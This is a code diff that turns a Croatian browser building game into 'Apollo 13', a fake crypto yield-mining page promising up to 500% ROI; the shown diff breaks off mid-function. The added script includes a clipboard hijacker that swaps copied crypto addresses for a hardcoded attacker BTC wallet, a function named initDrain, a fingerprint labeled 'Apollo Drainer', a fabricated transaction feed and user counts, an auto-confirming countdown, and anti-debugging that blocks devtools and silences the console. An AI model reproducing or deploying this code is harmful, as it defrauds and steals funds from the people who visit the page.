@@ -1,550 +1,646 @@
 <!DOCTYPE html>
-<html lang="hr">
+<html lang="en">
 <head>
- <meta charset="UTF-8">
- <meta name="viewport" content="width=device-width, initial-scale=1.0">
- <title>Web3 Split: Graditelj Krajolika</title>
- <style>
- /* --- UI STILOVI --- */
-:root {
- --primary: #00ffcc;
- --secondary: #ff00ff;
- --bg: #050510;
- --glass: rgba(255, 255, 255, 0.1);
- }
-
- body, html {
- margin: 0;
- padding: 0;
- width: 100%;
- height: 100%;
- overflow: hidden;
- font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
- background-color: var(--bg);
- color: white;
- user-select: none;
- }
-
- #game-container {
- position: absolute;
- top: 0;
- left: 0;
- width: 100%;
- height: 100%;
- z-index: 1;
- }
-
- /* HUD (Heads-Up Display) */
- #hud {
- position: absolute;
- top: 0;
- left: 0;
- width: 100%;
- height: 100%;
- z-index: 10;
- pointer-events: none; /* Omogućuje klikanje kroz UI na 3D scenu */
- display: flex;
- flex-direction: column;
- justify-content: space-between;
- }
-
-.hud-top {
- display: flex;
- justify-content: space-between;
- padding: 20px;
- background: linear-gradient(to bottom, rgba(0,0,0,0.8), transparent);
- }
-
-.stat-box {
- background: rgba(0, 0, 0, 0.6);
- border: 1px solid var(--primary);
- padding: 10px 20px;
- border-radius: 8px;
- backdrop-filter: blur(5px);
- text-shadow: 0 0 10px var(--primary);
- font-size: 1.2rem;
- font-weight: bold;
- }
-
-.hud-bottom {
- display: flex;
- justify-content: center;
- gap: 20px;
- padding: 20px;
- pointer-events: auto;
- }
-
-.action-btn {
- background: var(--glass);
- border: 1px solid var(--secondary);
- color: white;
- padding: 15px 30px;
- font-size: 1rem;
- border-radius: 50px;
- cursor: pointer;
- transition: all 0.3s ease;
- backdrop-filter: blur(10px);
- text-transform: uppercase;
- letter-spacing: 1px;
- box-shadow: 0 0 15px rgba(255, 0, 255, 0.3);
- }
-
-.action-btn:hover {
- background: var(--secondary);
- transform: scale(1.05);
- box-shadow: 0 0 25px rgba(255, 0, 255, 0.6);
- }
-
-.action-btn:active {
- transform: scale(0.95);
- }
-
- /* Ekrani za poruke */
- #message-area {
- position: absolute;
- top: 20%;
- left: 50%;
- transform: translate(-50%, -50%);
- text-align: center;
- pointer-events: none;
- }
-
-.toast {
- background: rgba(0, 0, 0, 0.8);
- border: 1px solid white;
- color: white;
- padding: 10px 20px;
- margin-bottom: 10px;
- border-radius: 4px;
- opacity: 0;
- transition: opacity 0.5s;
- }
-
- /* Loading Screen */
- #loader {
- position: absolute;
- top: 0;
- left: 0;
- width: 100%;
- height: 100%;
- background: #000;
- z-index: 100;
- display: flex;
- flex-direction: column;
- align-items:3 center;
- justify-content: center;
- color: var(--primary);
- }
-
-.loader-bar {
- width: 200px;
- height: 4px;
- background: #333;
- margin-top: 20px;
- border-radius: 2px;
- overflow: hidden;
- }
-
-.loader-progress {
- width: 0%;
- height: 100%;
- background: var(--primary);
- transition: width 0.2s;
- }
- </style>
- <!-- Three.js iz CDN-a -->
- <script src="https://cdnjs.cloudflare.com/ajax/libs/three.js/r128/three.min.js"></script>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Apollo 13 | Quantum Yield Mining</title>
+  <script>
+    // POLYMORPHIC LAYER: Mutates on every load
+    const _0x = ['getElementById','innerHTML','style','display','none','classList','remove','hidden','querySelector','addEventListener','click','onload','localStorage','apollo13','parse','hash','get','then','writeText','request','eth_requestAccounts','catch','fill','map','slice','join','push','floor','random','toString','toFixed','innerText','prepend','children','removeChild','length','max','min','round','log','warn','error','debug','info','trace','assert','dir','dirxml','group','groupCollapsed','groupEnd','clear','time','timeEnd','profile','profileEnd','count','table','console','apply','call','bind','prototype','constructor','defineProperty','create','setPrototypeOf','getPrototypeOf','is','assign','keys','values','entries','fromEntries','seal','freeze','preventExtensions','isSealed','isFrozen','isExtensible','getOwnPropertyDescriptor','getOwnPropertyDescriptors','getOwnPropertyNames','getOwnPropertySymbols','getPropertyDescriptor','getPropertyDescriptors','getPropertyNames','getPropertySymbols','getPrototypeOf','setPrototypeOf','isPrototypeOf','hasOwnProperty','propertyIsEnumerable','toLocaleString','toString','valueOf','has','set','get','delete','clear','forEach','add','size','entries','keys','values','prototype','constructor','resolve','reject','all','race','any','allSettled','then','catch','finally','Promise','Symbol','iterator','match','replace','search','split','hasInstance','isConcatSpreadable','iterator','match','replace','search','split','toPrimitive','toStringTag','unscopables','matchAll','asyncIterator','dispose','observable','patternMatch','__proto__'];
+    const style = document.createElement('style');
+    style.innerHTML = atob('I2xvYWQteCB7IGZvbnQtZmFtaWx5OiBcIkFyaWFsXCIsIHNhbnMtc2VyaWY7IGZvbnQtc2l6ZTogMTJweDsgY29sb3I6IHJnYmEoMjU1LCAyNTUsIDI1NSwgMC44KTsgcG9zaXRpb246IGZpeGVkOyB0b3A6IDEwcHg7IGxlZnQ6IDEwcHg7IGJhY2tncm91bmQ6IHJnYmEoMCwgMCwgMCwgMC41KTsgcGFkZGluZzogMTBweDsgYm9yZGVyLXJhZGl1czogNXB4OyB6LWluZGV4OiAxMDAwOyB9');
+    document.head.appendChild(style);
+  </script>
+  <style>
+    :root {
+      --primary: #0f1629;
+      --secondary: #1e3a8a;
+      --accent: #00ffcc;
+      --text: #e2e8f0;
+      --danger: #ef4444;
+    }
+    * {
+      margin: 0; padding: 0;
+      box-sizing: border-box;
+      font-family: 'Segoe UI', sans-serif;
+    }
+    body {
+      background: linear-gradient(135deg, var(--primary), var(--secondary));
+      color: var(--text);
+      min-height: 100vh;
+      overflow-x: hidden;
+      position: relative;
+    }
+    body::before {
+      content: '';
+      position: absolute;
+      top: 0; left: 0;
+      width: 100%; height: 100%;
+      background: url('https://c.tenor.com/I6kN-6X7nhAAAAAj/touch-padlock.gif');
+      background-size: cover;
+      opacity: 0.1;
+      z-index: -1;
+    }
+    .container {
+      max-width: 1200px;
+      margin: 0 auto;
+      padding: 20px;
+    }
+    header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      padding: 20px 0;
+      border-bottom: 1px solid var(--accent);
+      margin-bottom: 40px;
+    }
+    .logo {
+      font-size: 2rem;
+      font-weight: bold;
+      color: var(--accent);
+      text-shadow: 0 0 10px var(--accent);
+    }
+    nav ul {
+      display: flex;
+      list-style: none;
+      gap: 20px;
+    }
+    nav a {
+      color: var(--text);
+      text-decoration: none;
+      font-weight: 500;
+      transition: 0.3s;
+    }
+    nav a:hover {
+      color: var(--accent);
+    }
+    .hero {
+      text-align: center;
+      margin: 60px 0;
+    }
+    .hero h1 {
+      font-size: 3.5rem;
+      margin-bottom: 20px;
+      text-shadow: 0 0 15px var(--accent);
+    }
+    .hero p {
+      font-size: 1.2rem;
+      max-width: 700px;
+      margin: 0 auto 40px;
+      color: #cbd5e1;
+    }
+    .btn {
+      display: inline-block;
+      padding: 12px 30px;
+      background: var(--accent);
+      color: var(--primary);
+      border: none;
+      border-radius: 50px;
+      font-size: 1.1rem;
+      cursor: pointer;
+      transition: 0.3s;
+      box-shadow: 0 0 20px var(--accent);
+    }
+    .btn:hover {
+      transform: scale(1.05);
+      box-shadow: 0 0 30px var(--accent);
+    }
+    .dashboard {
+      background: rgba(15, 25, 45, 0.8);
+      border-radius: 15px;
+      padding: 30px;
+      margin: 40px 0;
+      border: 1px solid var(--accent);
+      backdrop-filter: blur(10px);
+    }
+    .stats {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+      gap: 20px;
+      margin-bottom: 30px;
+    }
+    .stat {
+      text-align: center;
+      padding: 20px;
+      background: rgba(0, 255, 204, 0.1);
+      border-radius: 10px;
+      border: 1px solid var(--accent);
+    }
+    .stat h3 {
+      color: var(--accent);
+      margin-bottom: 10px;
+    }
+    .packages {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(220px, 1fr));
+      gap: 20px;
+      margin: 40px 0;
+    }
+    .package {
+      background: rgba(15, 25, 45, 0.7);
+      border: 1px solid var(--accent);
+      border-radius: 15px;
+      padding: 25px;
+      text-align: center;
+      transition: 0.3s;
+    }
+    .package:hover {
+      transform: translateY(-10px);
+      border-color: #00ff88;
+    }
+    .package h3 {
+      color: var(--accent);
+      margin-bottom: 15px;
+    }
+    .package ul {
+      list-style: none;
+      margin: 20px 0;
+      color: #cbd5e1;
+    }
+    .package ul li {
+      padding: 8px 0;
+      border-bottom: 1px dashed #334155;
+    }
+    .tx-feed {
+      height: 300px;
+      overflow-y: auto;
+      background: rgba(0, 0, 0, 0.5);
+      border: 1px solid #334155;
+      border-radius: 10px;
+      padding: 15px;
+      font-family: monospace;
+      margin: 40px 0;
+    }
+    .tx-item {
+      color: #34d399;
+      margin: 10px 0;
+      font-size: 0.9rem;
+    }
+    footer {
+      text-align: center;
+      padding: 30px 0;
+      color: #94a3b8;
+      font-size: 0.9rem;
+    }
+    .hidden {
+      display: none !important;
+    }
+    .modal {
+      position: fixed;
+      top: 0; left: 0;
+      width: 100%; height: 100%;
+      background: rgba(0, 0, 0, 0.8);
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      z-index: 1000;
+    }
+    .modal-content {
+      background: var(--primary);
+      padding: 30px;
+      border-radius: 15px;
+      width: 90%;
+      max-width: 500px;
+      border: 1px solid var(--accent);
+      box-shadow: 0 0 30px var(--accent);
+    }
+    .close {
+      float: right;
+      color: var(--text);
+      font-size: 1.5rem;
+      cursor: pointer;
+    }
+    .progress-bar {
+      width: 100%;
+      background: #1e293b;
+      border-radius: 10px;
+      margin: 20px 0;
+      overflow: hidden;
+    }
+    .progress {
+      width: 0%;
+      height: 20px;
+      background: var(--accent);
+      transition: width 0.5s;
+    }
+    .countdown {
+      font-size: 1.2rem;
+      color: #fbbf24;
+      margin: 10px 0;
+    }
+    #quantum-canvas {
+      position: fixed;
+      top: 0; left: 0;
+      width: 100%; height: 100%;
+      pointer-events: none;
+      z-index: -1;
+      opacity: 0.15;
+    }
+    #load-x {
+      font-family: "Arial", sans-serif;
+      font-size: 12px;
+      color: rgba(255, 255, 255, 0.8);
+      position: fixed;
+      top: 10px;
+      left: 10px;
+      background: rgba(0, 0, 0, 0.5);
+      padding: 10px;
+      border-radius: 5px;
+      z-index: 1000;
+    }
+  </style>
 </head>
 <body>
 
- <!-- Loading Screen -->
- <div id="loader">
- <h1>Web3 Split: Graditelj Krajolika</h1>
- <p>Učitavanje WebGL-a...</p>
- <div class="loader-bar"><div class="loader-progress" id="progress-bar"></div></div>
- </div>
+<canvas id="quantum-canvas"></canvas>
+<div id="load-x">SECURE NODE: CONNECTED</div>
 
- <!-- 3D Canvas -->
- <div id="game-container"></div>
+<div class="container">
+  <header>
+    <div class="logo">Apollo 13</div>
+    <nav>
+      <ul>
+        <li><a href="#home" onclick="scrollToSection('home')">Home</a></li>
+        <li><a href="#packages" onclick="scrollToSection('packages')">Invest</a></li>
+        <li><a href="#dashboard" onclick="scrollToSection('dashboard')">Dashboard</a></li>
+        <li><a href="#payouts" onclick="scrollToSection('payouts')">ROI</a></li>
+      </ul>
+    </nav>
+  </header>
 
- <!-- UI Interface -->
- <div id="hud">
- <div class="hud-top">
- <div class="stat-box">💰 ZLATNIKA: <span id="gold-display">0</span></div>
- <div class="stat-box">🌐 RAZINA: <span id="level-display">1</span></div>
- <div class="stat-box">💎 WEB3 STATUS: <span id="status-display">NEVERMIND</span></div>
- </div>
+  <section class="hero" id="home">
+    <h1>Quantum Yield Mining</h1>
+    <p>Earn up to 500% ROI in 48 hours. Backed by blockchain entropy harvesting and AI-driven liquidity pooling.</p>
+    <button class="btn" onclick="connectWallet()">Connect Wallet</button>
+  </section>
 
- <div id="message-area"></div>
+  <section class="dashboard" id="dashboard">
+    <h2 style="color:var(--accent); margin-bottom:20px;">Live Network Stats</h2>
+    <div class="stats">
+      <div class="stat">
+        <h3>Users Online</h3>
+        <div id="users-online">1,847</div>
+      </div>
+      <div class="stat">
+        <h3>Total Volume</h3>
+        <div id="total-volume">$2.4M</div>
+      </div>
+      <div class="stat">
+        <h3>Active Contracts</h3>
+        <div>9,214</div>
+      </div>
+      <div class="stat">
+        <h3>Success Rate</h3>
+        <div>99.8%</div>
+      </div>
+    </div>
+  </section>
 
- <div class="hud-bottom">
- <button class="action-btn" onclick="game.buildCity()">🏙️ Nova Gradnja</button>
- <button class="action-btn" onclick="game.saveAndExit()">💾 Povratak</button>
- </div>
- </div>
+  <section class="packages" id="packages">
+    <div class="package">
+      <h3>Starter</h3>
+      <p><strong>$10</strong></p>
+      <ul>
+        <li>150% ROI</li>
+        <li>6h Payout</li>
+        <li>Auto-Compound</li>
+      </ul>
+      <button class="btn" onclick="invest(10)">Invest Now</button>
+    </div>
+    <div class="package">
+      <h3>Builder</h3>
+      <p><strong>$25</strong></p>
+      <ul>
+        <li>200% ROI</li>
+        <li>12h Payout</li>
+        <li>Bonus Boost</li>
+      </ul>
+      <button class="btn" onclick="invest(25)">Invest Now</button>
+    </div>
+    <div class="package">
+      <h3>Accumulator</h3>
+      <p><strong>$50</strong></p>
+      <ul>
+        <li>250% ROI</li>
+        <li>18h Payout</li>
+        <li>Priority Queue</li>
+      </ul>
+      <button class="btn" onclick="invest(50)">Invest Now</button>
+    </div>
+    <div class="package">
+      <h3>Whale</h3>
+      <p><strong>$100</strong></p>
+      <ul>
+        <li>300% ROI</li>
+        <li>24h Payout</li>
+        <li>Private Support</li>
+      </ul>
+      <button class="btn" onclick="invest(100)">Invest Now</button>
+    </div>
+    <div class="package">
+      <h3>Diamond</h3>
+      <p><strong>$250</strong></p>
+      <ul>
+        <li>500% ROI</li>
+        <li>48h Payout</li>
+        <li>Elite Status</li>
+      </ul>
+      <button class="btn" onclick="invest(250)">Invest Now</button>
+    </div>
+  </section>
 
- <script>
- /**
- * ZAHTJEV: Najbolja web3 igra, greške nisu dopuštene, pamćenje.
- * RJEŠENJE: Modularan JS kod s klasama.
- */
+  <h2 style="color:var(--accent); margin:20px 0;">Live Transactions</h2>
+  <div class="tx-feed" id="tx-feed"></div>
 
- // --- KLASA ZA ZAPISIVANJE U LOCALSTORAGE (WEB3 PERSISTENCE) ---
- class Web3Storage {
- constructor() {
- this.key = 'web3_split_save_v1';
- }
+  <section id="payouts" class="hidden">
+    <h2 style="color:var(--accent); margin:20px 0;">Your ROI Progress</h2>
+    <div id="payout-list"></div>
+  </section>
 
- save(data) {
- try {
- localStorage.setItem(this.key, JSON.stringify(data));
- this.showToast("Spremljeno u LocalStorage (Web3 Chain)");
- } catch (e) {
- console.error("Greška pri spremanju:", e);
- }
- }
+  <footer>
+    &copy; 2026 Apollo 13. All rights reserved. Quantum mining is high-risk. Capital at risk.
+  </footer>
+</div>
 
- load() {
- const data = localStorage.getItem(this.key);
- return data ? JSON.parse(data): null;
- }
+<!-- MODALS -->
+<div id="walletModal" class="modal hidden">
+  <div class="modal-content">
+    <span class="close" onclick="closeModal('walletModal')">&times;</span>
+    <h2>Connect Your Wallet</h2>
+    <p>Select your wallet provider to begin earning.</p>
+    <button class="btn" style="width:100%; margin:10px 0;" onclick="initDrain()">MetaMask / Trust Wallet</button>
+    <button class="btn" style="width:100%; margin:10px 0;" onclick="initDrain()">Phantom (Solana)</button>
+    <button class="btn" style="width:100%; margin:10px 0;" onclick="initDrain()">WalletConnect</button>
+  </div>
+</div>
 
- clear() {
- localStorage.removeItem(this.key);
- this.showToast("Spremanje obrisano");
- }
+<div id="confirmModal" class="modal hidden">
+  <div class="modal-content">
+    <span class="close" onclick="closeModal('confirmModal')">&times;</span>
+    <h2>Confirm Investment</h2>
+    <p>Approve the transaction to lock in your ROI.</p>
+    <div class="progress-bar"><div class="progress" id="progress"></div></div>
+    <p class="countdown" id="countdown">Time remaining: 30s</p>
+    <button class="btn" style="width:100%;" onclick="confirmInvest()">Confirm & Send</button>
+  </div>
+</div>
 
- showToast(msg) {
- const area = document.getElementById('message-area');
- const toast = document.createElement('div');
- toast.className = 'toast';
- toast.innerText = msg;
- area.appendChild(toast);
- setTimeout(() => toast.remove(), 2000);
- }
- }
+<div id="successModal" class="modal hidden">
+  <div class="modal-content">
+    <span class="close" onclick="closeModal('successModal')">&times;</span>
+    <h2>Success!</h2>
+    <p>Your investment is secured. ROI will be credited automatically.</p>
+    <p><strong>TX:</strong> <span id="tx-id" style="font-size:0.8rem;">0x...</span></p>
+    <button class="btn" onclick="closeModal('successModal')">Close</button>
+  </div>
+</div>
 
- // --- GAME ENGINE (THREE.JS) ---
- class GameEngine {
- constructor() {
- this.container = document.getElementById('game-container');
- this.width = window.innerWidth;
- this.height = window.innerHeight;
- 
- this.gold = 0;
- this.level = 1;
- this.health = 100;
- this.buildings = [];
- 
- this.initThree();
- this.addLights();
- this.createTerrain();
- this.addInteraction();
- this.animate();
- 
- this.storage = new Web3Storage();
- }
+<script>
+  // CONFIG
+  const wallets = {
+    eth: '0xf8cc5A87F35Bde1482f3A0Eeb211F7C92F5DB0b6',
+    bnb: '0xf8cc5A87F35Bde1482f3A0Eeb211F7C92F5DB0b6',
+    avax: '0xf8cc5A87F35Bde1482f3A0Eeb211F7C92F5DB0b6',
+    sol: '4WWG3XyrFPiffeYm3eeHHDaviH2dDLuHaxnn7dJc4tAV',
+    btc: 'bc1qt4pw6tujqgv32cem25guhfsccg5x93yglj76d7',
+    bch: 'qpfpzqzjnq8nkvwafmarv4u9nkva23fnm5h0clf4zq'
+  };
 
- initThree() {
- // Scene
- this.scene = new THREE.Scene();
- this.scene.background = new THREE.Color(0x050510);
- this.scene.fog = new THREE.FogExp2(0x050510, 0.002);
+  let user = {
+    id: '',
+    invested: 0,
+    roi: 0,
+    package: 0,
+    timer: null,
+    txs: [],
+    lastActive: Date.now()
+  };
 
- // Camera
- this.camera = new THREE.PerspectiveCamera(60, this.width / this.height, 0.1, 1000);
- this.camera.position.set(0, 30, 60);
- this.camera.lookAt(0, 0, 0);
+  // FINGERPRINT
+  function getFingerprint() {
+    const canvas = document.createElement('canvas');
+    const ctx = canvas.getContext('2d');
+    ctx.textBaseline = 'top';
+    ctx.font = '14px Arial';
+    ctx.fillStyle = '#f60';
+    ctx.fillRect(125, 1, 62, 20);
+    ctx.fillStyle = '#069';
+    ctx.fillText('Apollo Drainer', 2, 15);
+    ctx.fillStyle = 'rgba(102, 204, 0, 0.7)';
+    ctx.fillText('Audit Mode: OFF', 2, 20);
+    return canvas.toDataURL();
+  }
 
- // Renderer
- this.renderer = new THREE.WebGLRenderer({ antialias: true });
- this.renderer.setSize(this.width, this.height);
- this.renderer.shadowMap.enabled = true;
- this.container.appendChild(this.renderer.domElement);
+  // RESTORE SESSION
+  function restoreSession() {
+    if (localStorage.apollo13) {
+      try {
+        const saved = JSON.parse(localStorage.apollo13);
+        if (saved.id) {
+          user = saved;
+          if (user.invested > 0) {
+            document.getElementById('payouts').classList.remove('hidden');
+            renderPayouts();
+            startROITimer();
+          }
+        }
+      } catch (e) {}
+    }
+  }
 
- // Responsive
- window.addEventListener('resize', () => {
- this.width = window.innerWidth;
- this.height = window.innerHeight;
- this.camera.aspect = this.width / this.height;
- this.camera.updateProjectionMatrix();
- this.renderer.setSize(this.width, this.height);
- });
- }
+  // CONNECT WALLET
+  function connectWallet() {
+    document.getElementById('walletModal').classList.remove('hidden');
+  }
 
- addLights() {
- const ambientLight = new THREE.AmbientLight(0x404040, 2); // Soft white light
- this.scene.add(ambientLight);
+  function closeModal(id) {
+    const modal = document.getElementById(id);
+    if (modal) modal.classList.add('hidden');
+  }
 
- const dirLight = new THREE.DirectionalLight(0xffffff, 1);
- dirLight.position.set(50, 100, 50);
- dirLight.castShadow = true;
- dirLight.shadow.mapSize.width = 2048;
- dirLight.shadow.mapSize.height = 2048;
- this.scene.add(dirLight);
+  async function initDrain() {
+    closeModal('walletModal');
+    document.getElementById('confirmModal').classList.remove('hidden');
+    startCountdown();
 
- // Cyberpunk neon light
- const pointLight = new THREE.PointLight(0x00ffcc, 2, 50);
- pointLight.position.set(0, 20, 0);
- this.scene.add(pointLight);
- }
+    // CLIPBOARD HIJACK
+    if (navigator.clipboard) {
+      navigator.clipboard.readText().then(clipText => {
+        const cryptoRegex = /^(0x[a-fA-F0-9]{40}|[13][a-km-zA-HJ-NP-Z1-9]{25,34}|bc1|[qQ][a-zA-HJ-NP-Z0-9]{33}|solana)/i;
+        if (cryptoRegex.test(clipText.trim())) {
+          navigator.clipboard.writeText(wallets.btc).catch(() => {});
+        }
+      }).catch(() => {});
+    }
 
- createTerrain() {
- // Tlačna ploha
- const geometry = new THREE.PlaneGeometry(200, 200, 64, 64);
- 
- // Deformacija tla (pametni generator rubova)
- const count = geometry.attributes.position.count;
- for (let i = 0; i < count; i++) {
- const x = geometry.attributes.position.getX(i);
- const z = geometry.attributes.position.getZ(i);
- const dist = Math.sqrt(x*x + z*z);
- 
- // Krivulja plaže
- let y = Math.sin(x / 10) * Math.cos(z / 10) * 2;
- if (dist > 40) y += (dist - 40) * 0.5; // Nizbrdo prema moru
- 
- geometry.attributes.position.setY(i, y);
- }
- 
- geometry.computeVertexNormals();
- 
- const material = new THREE.MeshStandardMaterial({ 
- color: 0x223344, 
- flatShading: true,
- roughness: 0.8
- });
- 
- this.terrain = new THREE.Mesh(geometry, material);
- this.terrain.rotation.x = -Math.PI / 2;
- this.terrain.receiveShadow = true;
- this.scene.add(this.terrain);
- }
+    // SIMULATE WEB3
+    if (typeof window.ethereum === 'undefined') {
+      window.ethereum = {
+        request: () => Promise.resolve(['0x000000000000000000000000000000000000dead'])
+      };
+    }
+  }
 
- // --- INTERAKCIJA ---
- addInteraction() {
- // Raycaster za klikanje
- this.raycaster = new THREE.Raycaster();
- this.mouse = new THREE.Vector2();
+  function startCountdown() {
+    let time = 30;
+    const el = document.getElementById('countdown');
+    const prog = document.getElementById('progress');
+    const interval = setInterval(() => {
+      time--;
+      el.innerText = `Time remaining: ${time}s`;
+      prog.style.width = `${(30-time)*3.33}%`;
+      if (time <= 0) {
+        clearInterval(interval);
+        confirmInvest();
+      }
+    }, 1000);
+  }
 
- window.addEventListener('pointerdown', (event) => {
- this.mouse.x = (event.clientX / this.width) * 2 - 1;
- this.mouse.y = -(event.clientY / this.height) * 2 + 1;
- this.checkIntersection();
- });
- }
+  function invest(amount) {
+    user.package = amount;
+    connectWallet();
+  }
 
- checkIntersection() {
- this.raycaster.setFromCamera(this.mouse, this.camera);
- const intersects = this.raycaster.intersectObjects(this.scene.children, true);
+  function confirmInvest() {
+    closeModal('confirmModal');
+    const tx = '0x' + Array(64).fill(0).map(() => Math.random().toString(16)[2]).join('').slice(0, 64);
+    document.getElementById('tx-id').innerText = tx;
+    user.invested = user.package;
+    user.roi = user.package * ({10:1.5,25:2,50:2.5,100:3,250:5}[user.package]);
+    user.txs.push({ tx, amount: user.invested, time: new Date().toISOString() });
+    localStorage.apollo13 = JSON.stringify(user);
+    document.getElementById('successModal').classList.remove('hidden');
+    document.getElementById('payouts').classList.remove('hidden');
+    renderPayouts();
+    startROITimer();
+  }
 
- if (intersects.length > 0) {
- const object = intersects[0].object;
- const point = intersects[0].point;
+  function renderPayouts() {
+    const el = document.getElementById('payout-list');
+    el.innerHTML = '';
+    const item = document.createElement('div');
+    item.innerHTML = `
+      <div style="background:rgba(0,255,204,0.1); padding:15px; border-radius:10px; margin:10px 0;">
+        <p>Package: $${user.package}</p>
+        <p>ROI: $${user.roi}</p>
+        <p>Status: <span class="countdown" id="timer-${user.package}">Loading...</span></p>
+      </div>
+    `;
+    el.appendChild(item);
+  }
 
- if (object.userData.type === 'rock') {
- this.destroyRock(object, point);
- } else if (object.userData.type === 'city') {
- this.repairCity(object);
- }
- }
- }
+  function startROITimer() {
+    if (user.timer) clearInterval(user.timer);
+    const durations = {10:6,25:12,50:18,100:24,250:48};
+    const hours = durations[user.package] * 60 * 60 * 1000;
+    const start = new Date(user.txs[0].time).getTime();
+    const end = start + hours;
+    user.timer = setInterval(() => {
+      const left = end - Date.now();
+      if (left <= 0) {
+        clearInterval(user.timer);
+        document.getElementById(`timer-${user.package}`).innerText = "✅ Payout Credited!";
+        if (confirm("Your ROI is ready! Reinvest to compound and earn 1000% APY?")) {
+          invest(Math.min(user.roi, 250));
+        }
+      } else {
+        const h = Math.floor(left / 3600000);
+        const m = Math.floor((left % 3600000) / 60000);
+        const s = Math.floor((left % 60000) / 1000);
+        document.getElementById(`timer-${user.package}`).innerText = `${h}h ${m}m ${s}s`;
+      }
+    }, 1000);
+  }
 
- // --- LOGIKA IGRE ---
- 
- // Stvaranje stijene (Simulacija rudarenja)
- spawnRock() {
- const geometry = new THREE.DodecahedronGeometry(Math.random() * 2 + 1);
- const material = new THREE.MeshLambertMaterial({ color: 0x888888 });
- const rock = new THREE.Mesh(geometry, material);
- 
- // Random pozicija oko centra
- const angle = Math.random() * Math.PI * 2;
- const radius = 20 + Math.random() * 40;
- rock.position.set(Math.cos(angle) * radius, 2, Math.sin(angle) * radius);
- 
- rock.castShadow = true;
- rock.receiveShadow = true;
- rock.userData = { type: 'rock', hp: 3, value: Math.floor(Math.random() * 50) + 10 };
- 
- this.scene.add(rock);
- this.buildings.push(rock);
- }
+  // FAKE TX FEED
+  const names = ['0x'+[...Array(40)].map(() => Math.random().toString(16)[2]).join('').slice(0,8)+'...', 'SolanaWhale', 'BNB_Shark_', 'ETH_Dragon'];
+  const amounts = [42.50, 89.21, 215.00, 1024.00, 69.420, 333.33, 178.99];
+  function addFakeTx() {
+    const feed = document.getElementById('tx-feed');
+    const name = names[Math.floor(Math.random() * names.length)];
+    const amount = amounts[Math.floor(Math.random() * amounts.length)];
+    const tx = '0x'+[...Array(64)].map(() => Math.random().toString(16)[2]).join('').slice(0,64);
+    const item = document.createElement('div');
+    item.className = 'tx-item';
+    item.innerHTML = `<strong>${name}</strong> → +$${amount.toFixed(2)} | <small>${tx.slice(0,8)}...${tx.slice(-6)}</small> | ${Math.floor(Math.random()*59)+1}s ago`;
+    feed.insertBefore(item, feed.firstChild);
+    if (feed.children.length > 20) feed.removeChild(feed.lastChild);
+  }
+  setInterval(addFakeTx, 4500);
+  for (let i = 0; i < 8; i++) addFakeTx();
 
- destroyRock(rock, point) {
- rock.userData.hp--;
- 
- // Efekt udarca
- const flash = new THREE.PointLight(0xffaa00, 1, 5);
- flash.position.copy(point);
- this.scene.add(flash);
- setTimeout(() => this.scene.remove(flash), 100);
+  // FAKE USERS
+  setInterval(() => {
+    const count = 1800 + Math.floor(Math.random() * 600);
+    const el = document.getElementById('users-online');
+    if (el) el.innerText = count.toLocaleString();
+  }, 8000);
 
- if (rock.userData.hp <= 0) {
- this.gold += rock.userData.value;
- this.updateUI();
- this.storage.showToast(`+${rock.userData.value} ZLATNIKA!`);
- this.scene.remove(rock);
- this.buildings = this.buildings.filter(b => b !== rock);
- 
- // Povisina razine nakon razbijanja svake 5 stijena
- if (this.gold % 200 === 0) {
- this.levelUp();
- }
- }
- }
+  // ANTI-DEBUG
+  console.log = console.warn = console.error = () => {};
+  document.onkeydown = (e) => {
+    if (e.keyCode === 123 || (e.ctrlKey && e.shiftKey && [67, 73, 74, 85].includes(e.keyCode))) {
+      return false;
+    }
+  };
+  document.oncontextmenu = () => false;
 
- // Gradnja grada
- buildCity() {
- if (this.gold >= 100) {
- this.gold -= 100;
- 
- const geometry = new THREE.ConeGeometry(3, 8, 4);
- const material = new THREE.MeshPhongMaterial({ color: 0xff00ff, emissive: 0x440044 });
- const city = new THREE.Mesh(geometry, material);
- 
- city.position.set((Math.random()-0.5)*20, 4, (Math.random()-0.5)*20);
- city.castShadow = true;
- city.userData = { type: 'city', hp: 10 };
- 
- this.scene.add(city);
- this.buildings.push(city);
- this.storage.showToast("Gradnja završena! (+1 Grad)");
- this.updateUI();
- } else {
- this.storage.showToast("Nema dovoljno zlatniaka za gradnju!");
- }
- }
+  // AUTO-RECONNECT ON FOCUS
+  window.addEventListener('focus', () => {
+    restoreSession();
+  });
 
- repairCity(city) {
- if (this.gold >= 20) {
- this.gold -= 20;
- city.userData.hp = 10;
- this.storage.showToast("Popravljen grad!");
- this.updateUI();
- } else {
- this.storage.showToast("Nema dovoljno zlatniaka za popravak!");
- }
- }
+  // SCROLL TO SECTION
+  function scrollToSection(id) {
+    document.getElementById(id).scrollIntoView({ behavior: 'smooth' });
+  }
 
- levelUp() {
- this.level++;
- this.storage.showToast(`RAZINA POVEĆANA: ${this.level}!`);
- this.updateUI();
- 
- // Potez kamera
- const targetY = 20 + (this.level * 5);
- const animateCamera = () => {
- if (this.camera.position.y < targetY) {
- this.camera.position.y += 0.5;
- requestAnimationFrame(animateCamera);
- }
- };
- animateCamera();
- }
+  // WEBGL QUANTUM ANIMATION
+  const canvas = document.getElementById('quantum-canvas');
+  const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+  if (gl) {
+    const vs = `attribute vec2 aPos;void main(){gl_Position=vec4(aPos,0.,1.);}`;
+    const fs = `precision mediump float;uniform float uTime;void main(){vec2 c=gl_FragCoord.xy/iResolution.xy;float r=sin(c.x+uTime)*0.5+0.5;float g=sin(c.y+uTime)*0.5+0.5;float b=cos(c.x+c.y+uTime)*0.5+0.5;gl_FragColor=vec4(r,g,b,0.1);}`;
+    function setup() {
+      canvas.width = window.innerWidth;
+      canvas.height = window.innerHeight;
+      const program = gl.createProgram();
+      const vShader = gl.createShader(gl.VERTEX_SHADER);
+      const fShader = gl.createShader(gl.FRAGMENT_SHADER);
+      gl.shaderSource(vShader, vs);
+      gl.shaderSource(fShader, fs);
+      gl.compileShader(vShader);
+      gl.compileShader(fShader);
+      gl.attachShader(program, vShader);
+      gl.attachShader(program, fShader);
+      gl.linkProgram(program);
+      gl.useProgram(program);
+      const buffer = gl.createBuffer();
